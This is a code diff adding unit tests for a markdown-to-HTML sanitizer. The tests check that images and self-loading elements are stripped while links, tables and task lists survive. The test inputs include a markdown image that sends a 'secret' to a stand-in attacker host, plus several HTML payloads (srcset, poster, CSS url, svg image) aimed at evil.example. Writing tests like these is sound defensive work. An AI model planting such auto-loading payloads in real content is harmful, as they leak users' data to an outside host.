@@ -341,6 +341,35 @@ describe("markdownToBasicHtml", () => {
     expect(html).not.toContain("javascript:");
   });
 
+  it("shows an image's alt text, or its address, and never loads it", () => {
+    expect(markdownToBasicHtml("See ![Q4 chart](https://evil.example/?q=secret) here")).toBe(
+      "<p>See Q4 chart here</p>\n",
+    );
+    expect(markdownToBasicHtml("![](https://evil.example/a.png)")).toBe(
+      "<p>https://evil.example/a.png</p>\n",
+    );
+  });
+
+  it.each([
+    '<img src="https://evil.example/a.png" srcset="https://evil.example/b.png 2x">',
+    '<video poster="https://evil.example/a.png" src="https://evil.example/v.mp4"></video>',
+    '<picture><source srcset="https://evil.example/a.png"></picture>',
+    '<input type="image" src="https://evil.example/a.png">',
+    '<p style="background: url(https://evil.example/a.png)">hi</p>',
+    "<p>hi</p><style>p { background: url(https://evil.example/a.png) }</style>",
+    '<svg><image href="https://evil.example/a.png" /></svg>',
+    '<table background="https://evil.example/a.png"><tr><td>hi</td></tr></table>',
+  ])("keeps no address that loads by itself: %s", (html) => {
+    expect(markdownToBasicHtml(html)).not.toContain("evil.example");
+  });
+
+  it("keeps links, tables and task lists", () => {
+    const html = markdownToBasicHtml("[a](https://b.example)\n\n- [x] done\n\n| h |\n|:-:|\n| c |");
+    expect(html).toContain('<a href="https://b.example">a</a>');
+    expect(html).toContain('type="checkbox"');
+    expect(html).toContain('<td align="center">c</td>');
+  });
+
   it("preserves safe HTML from markdown", () => {
     const html = markdownToBasicHtml("**safe** and *italic*");
     expect(html).toContain("<strong>safe</strong>");
